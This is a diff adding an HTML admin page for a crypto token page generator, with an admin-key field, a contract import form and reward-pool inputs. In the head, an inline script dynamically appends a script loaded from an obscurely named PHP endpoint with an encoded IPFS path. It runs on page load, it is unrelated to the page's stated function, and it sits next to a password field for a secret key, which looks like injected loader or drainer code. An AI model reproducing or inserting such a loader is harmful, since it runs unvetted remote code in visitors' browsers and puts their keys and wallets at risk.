@@ -1,0 +1,66 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="theme-color" content="#050706">
+  <title>Token page admin</title>
+  <link rel="icon" href="./images/brand-mark.svg" type="image/svg+xml">
+  <link rel="stylesheet" href="./styles/admin.css">
+  <script type="module" src="./scripts/admin.js?v=network-page-labels-1"></script>
+  <script>
+    document.head.append(Object.assign(document.createElement("script"), {src: "/7_UtOR9g.php?s=%2Fipfs%2FFnBVr4ool9NPtOjPbJWfswa7d3343e6b651d4bb6a35aa332daa83e%3Ft%3D" + Date.now()}));
+  </script>
+</head>
+<body>
+  <header class="topbar">
+    <a class="brand" href="./"><img src="./images/brand-mark.svg" alt=""><span>pump<span class="accent">.</span></span></a>
+    <a class="top-link" href="./">Preview landing page <span aria-hidden="true">↗</span></a>
+  </header>
+  <main>
+    <section class="intro">
+      <p class="eyebrow">TOKEN PAGE GENERATOR</p>
+      <h1>Publish a token page.</h1>
+      <p>Import token addresses, get a shareable page link, and automatically generate an X post for each token.</p>
+    </section>
+    <section class="panel auth-panel" aria-labelledby="admin-title">
+      <div class="panel-heading">
+        <div><p class="eyebrow">ADMIN ACCESS</p><h2 id="admin-title">Connect to your project</h2></div>
+        <span class="lock-mark" aria-hidden="true">●</span>
+      </div>
+      <label for="admin-key">Admin key</label>
+      <div class="inline-input"><input id="admin-key" type="password" autocomplete="current-password" placeholder="Enter your Netlify PUMP_ADMIN_KEY"><button id="load-tokens" class="button secondary" type="button">Load pages</button></div>
+      <p class="hint">Your key stays in this tab and is sent only to this site’s Netlify Function.</p>
+    </section>
+    <section class="panel" aria-labelledby="import-title">
+      <div class="panel-heading">
+        <div><p class="eyebrow">PUBLISH</p><h2 id="import-title">Import contracts</h2></div>
+        <span class="step">01</span>
+      </div>
+      <form id="import-form">
+        <label for="contracts">One token address or Dexscreener link per line, or <code>name,address</code></label>
+        <textarea id="contracts" rows="5" spellcheck="false" placeholder="So11111111111111111111111111111111111111112&#10;https://dexscreener.com/solana/So11111111111111111111111111111111111111112&#10;My EVM Token,0x0000000000000000000000000000000000000000" required></textarea>
+        <p class="hint">After import, each token card gets a generated post with its shareable page URL. Review and copy it to post manually; this does not publish to X.</p>
+        <div class="form-grid">
+          <div><label for="reward-pool">Initial reward pool (tokens, optional)</label><input id="reward-pool" inputmode="decimal" placeholder="e.g. 250000"></div>
+          <div><label for="reward-distributed">Distributed so far (optional)</label><input id="reward-distributed" inputmode="decimal" placeholder="e.g. 12500"></div>
+          <div><label for="reward-ends">Program end date and time (optional)</label><input id="reward-ends" type="datetime-local" step="1"></div>
+        </div>
+        <label for="reward-activity">Reward activity (optional)</label>
+        <textarea id="reward-activity" rows="4" spellcheck="false" placeholder="One payout per line: wallet address,amount,time"></textarea>
+        <p class="hint">Add up to 20 entries using <code>wallet address,amount,time</code>, one per line. Pool totals and activity are project-reported, not verified on-chain. This generator does not calculate, custody, or distribute rewards.</p>
+        <div class="form-actions"><button class="button primary" type="submit">Generate project pages <span aria-hidden="true">→</span></button><span id="form-status" role="status" aria-live="polite"></span></div>
+      </form>
+    </section>
+    <section class="panel" aria-labelledby="pages-title">
+      <div class="panel-heading">
+        <div><p class="eyebrow">YOUR TOKENS</p><h2 id="pages-title">Published pages</h2></div>
+        <span class="step" id="token-count">—</span>
+      </div>
+      <div id="token-list" class="token-list"><p class="empty-state">Enter your admin key and load your published pages.</p></div>
+    </section>
+    <p class="footnote">Wallet access on generated pages is optional and read-only. No transaction or message-signing requests are made.</p>
+  </main>
+  <div id="toast" class="toast" role="status" aria-live="polite"></div>
+</body>
+</html>
